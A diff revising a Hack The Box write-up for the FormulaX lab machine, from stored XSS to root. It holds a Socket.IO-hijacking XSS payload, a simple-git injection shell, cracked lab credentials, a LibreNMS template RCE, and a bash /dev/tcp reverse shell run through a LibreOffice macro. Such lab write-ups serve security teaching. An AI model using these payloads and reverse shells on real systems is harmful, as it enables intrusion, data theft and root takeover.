@@ -6,11 +6,13 @@ thumbnail: https://labs.hackthebox.com/storage/avatars/897faece9f60bf69d8e109833
 active: false
 ---
 
+FormulaX is a Hard Linux box that chains a run of web bugs. Stored XSS against a support chat leaks the admin's socket traffic and a hidden dev subdomain, a vulnerable `simple-git` call there gives the first shell, and from there it runs through cracked Mongo and LibreNMS credentials to a `sudo` LibreOffice macro that executes code as root.
+
 # XSS
 
-The page [http://formulax.htb/restricted/contact](http://formulax.htb/restricted/contact) is weak to XSS.
+The support chat at [http://formulax.htb/restricted/contact](http://formulax.htb/restricted/contact) is vulnerable to stored XSS: whatever you send is rendered in the admin's browser when they read it.
 
-Heres the working payload, eval a decoded base64 string for multiline code.
+The payload below decodes and evals a base64 blob, which keeps the multi-line script readable:
 
 ```html
 <img
@@ -19,7 +21,7 @@ Heres the working payload, eval a decoded base64 string for multiline code.
 />
 ```
 
-Here we listen to the admin's web socket, homing phone any of the data.
+The decoded script attaches to the admin's Socket.IO connection and sends each message back to my listener:
 
 ```js
 var script = document.createElement("script");
@@ -38,15 +40,11 @@ script.src = "/socket.io/socket.io.js";
 document.head.appendChild(script);
 ```
 
-We get a new domain: [http://dev-git-auto-update.chatbot.htb/](http://dev-git-auto-update.chatbot.htb/)
+The leaked chat history points at a new subdomain: [http://dev-git-auto-update.chatbot.htb/](http://dev-git-auto-update.chatbot.htb/)
 
 # Shell
 
-The page has an input for a url.
-
-If we enter anything we get an error `Error: Failed to Clone`
-
-Google search `git clone rce`, find: [https://security.snyk.io/vuln/SNYK-JS-SIMPLEGIT-3112221](https://security.snyk.io/vuln/SNYK-JS-SIMPLEGIT-3112221)
+That page has a single input for a URL and returns `Error: Failed to Clone` on anything I give it, so it's running `git clone` on the input. Searching "git clone rce" turns up an argument-injection bug in `simple-git` ([SNYK-JS-SIMPLEGIT-3112221](https://security.snyk.io/vuln/SNYK-JS-SIMPLEGIT-3112221)) that abuses `ext::` to run a command:
 
 ```sh
 nc -lvnp 4444
@@ -56,14 +54,14 @@ python3 -c 'import pty; pty.spawn("/bin/bash")'
 
 # Enumeration
 
-While linpeas ran I downloaded the ~/ directory to look through the app code. It's running Mongodb, we can use mongo cli to look through it.
+While linpeas ran, I pulled down the home directory to read the app's source. It uses MongoDB, so the `mongo` CLI can dump it:
 
 ```sh
 use testing
 db.users.find().pretty()
 ```
 
-We find hash we can crack.
+One of the users has a bcrypt hash that cracks:
 
 ```
 frank_dorky:$2b$10$hrB/by.tb/4ABJbbt1l4/ep/L4CTY6391eSETamjLp7s.elpsB4J6:manchesterunited
@@ -72,20 +70,19 @@ frank_dorky:$2b$10$hrB/by.tb/4ABJbbt1l4/ep/L4CTY6391eSETamjLp7s.elpsB4J6:manches
 Username: `frank_dorky`
 Password: `manchesterunited`
 
-Port 3000 running LibreNMS, forward port:
+There's also a service on port 3000, LibreNMS, bound to localhost, so forward it over SSH:
 
 ```sh
 ssh -L 3000:localhost:3000 frank_dorky@formulax.htb
 ```
 
-[https://community.librenms.org/t/adding-new-users-in-librenms/20654/12](https://community.librenms.org/t/adding-new-users-in-librenms/20654/12)
-We can create a user by running `/opt/librenms/adduser.php <user> <pass> 10`
+Following the [LibreNMS docs](https://community.librenms.org/t/adding-new-users-in-librenms/20654/12), create an admin account (level 10) with its helper: `/opt/librenms/adduser.php <user> <pass> 10`.
 
-Go to `/validate`, the web server needs to be at "Ok", add `127.0.0.1 librenms.com` to `/etc/hosts`.
+The `/validate` page needs the web server showing "Ok" first, which means adding `127.0.0.1 librenms.com` to `/etc/hosts`.
 
-Alert Template page has an RCE: [https://www.sonarsource.com/blog/itc-s-a-snmp-trap-gaining-code-execution-on-librenms/](https://www.sonarsource.com/blog/itc-s-a-snmp-trap-gaining-code-execution-on-librenms/)
+The Alert Templates feature has a template-injection RCE, written up by Sonar: [https://www.sonarsource.com/blog/itc-s-a-snmp-trap-gaining-code-execution-on-librenms/](https://www.sonarsource.com/blog/itc-s-a-snmp-trap-gaining-code-execution-on-librenms/)
 
-Add to `Template` section.
+Drop a PHP payload into the `Template` field:
 
 ```php
 @php
@@ -95,14 +92,14 @@ Add to `Template` section.
 
 # Librenms Database
 
-Same process as before, there's an .custom.env file which reveals the SQL credentials.
+As before, read the app's `.custom.env`, which holds the database credentials:
 
 ```sh
 mysql -u kay_relay -p
 mychemicalformulaX
 ```
 
-If we look at the librenms db's user table, we find a hash for user admin (real-name Kai Relay).
+The LibreNMS `users` table has a hash for the `admin` account, whose real name is Kai Relay:
 
 ```sh
 +-------------+--------------------------------------------------------------+-------------+-------------------------+
@@ -114,7 +111,7 @@ If we look at the librenms db's user table, we find a hash for user admin (real-
 +-------------+--------------------------------------------------------------+-------------+-------------------------+
 ```
 
-Just a waste of time anyway, ssh and db password are the same.
+Cracking it turns out to be unnecessary: the database password also works for Kai's SSH login.
 
 ```sh
 ssh kay_relay@formulax.htb
@@ -123,38 +120,36 @@ mychemicalformulaX
 
 # Privilege Escalation
 
-Running `sudo -l` we find:
+`sudo -l` shows one allowed command:
 
 ```
 User kai_relay may run the following commands on forumlax:
     (ALL) NOPASSWD: /usr/bin/office.sh
 ```
 
-which looks like this:
+The script runs LibreOffice headless on a UNO socket:
 
 ```sh
 /usr/bin/soffice --calc --accept="socket,host=localhost,port=2002;urp;" --norestore --nologo --nodefault --headless
 ```
 
-Run `file /usr/bin/soffice` to find it's a symlink to libreoffice, `--calc` launches their spreadsheet software.
-If it wasn't obvious enough, "FormulaX" hints towards exploiting spreadsheets.
+`soffice` is a symlink to LibreOffice, and `--calc` opens its spreadsheet app on that accessible socket. The box name is the hint: this is a LibreOffice macro exploit.
 
-It's not an actual formula injection like I was expecting, but here's a POC I found after some searching: [https://www.exploit-db.com/exploits/46544](https://www.exploit-db.com/exploits/46544)
+It isn't the formula injection I first expected. The working route is a Python macro over the UNO socket, based on this PoC: [https://www.exploit-db.com/exploits/46544](https://www.exploit-db.com/exploits/46544)
 
-Change last line to:
-`shell_execute.execute("/tmp/pwn.sh", '',1)`
+Change the macro's last line to launch a script: `shell_execute.execute("/tmp/pwn.sh", '',1)`
 
-Reverse shell at `/tmp/pwn.sh`:
+Put the reverse shell in `/tmp/pwn.sh`:
 
 ```sh
 #!/bin/bash
 bash -i >& /dev/tcp/10.10.15.64/4444 0>&1
 ```
 
-Once listening finally run:
+With a listener up, trigger the macro:
 
 ```sh
 python3 libreofficeRCE.py --host localhost --port 2002
 ```
 
-Rooted
+That returns a root shell.
